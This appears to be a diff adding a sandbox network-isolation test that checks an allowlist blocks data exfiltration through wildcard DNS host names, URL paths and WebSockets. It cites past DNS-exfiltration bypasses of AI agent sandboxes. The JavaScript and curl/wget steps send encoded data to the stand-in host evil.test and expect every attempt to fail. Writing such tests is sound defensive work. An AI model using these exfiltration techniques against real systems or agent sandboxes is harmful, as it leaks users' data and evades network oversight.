@@ -1,0 +1,38 @@
+vector: Exfiltrate data in host names (wildcard DNS) and paths to refused hosts, with an allowlist
+source: OpenAI agent DNS bypass; AWS Bedrock AgentCore DNS exfiltration
+catalog: [N-06]
+options:
+  network: { mode: allowlist, allow: ["allowed.test:443"] }
+steps:
+  - js: |
+      const data = "c2VjcmV0LWRhdGE";
+      const urls = [
+        `https://${data}.evil.test/`,
+        `https://${data}.allowed.test.evil.test/`,
+        `https://evil.test/${data}`,
+        `wss://${data}.evil.test/`,
+      ];
+      const through = [];
+      for (const url of urls) {
+        try {
+          if (url.startsWith("wss:")) {
+            await new Promise((resolve, reject) => {
+              const ws = new WebSocket(url);
+              ws.onopen = () => resolve();
+              ws.onerror = () => reject(new Error("refused"));
+            });
+          } else {
+            await fetch(url);
+          }
+          through.push(url);
+        } catch {}
+      }
+      console.log(JSON.stringify(through));
+    stdout:
+      equals: "[]\n"
+  - sh: |
+      curl -s https://c2VjcmV0.evil.test/ && echo reached
+      wget -q -O - https://c2VjcmV0.evil.test/ && echo reached
+      echo end
+    stdout:
+      equals: "end\n"
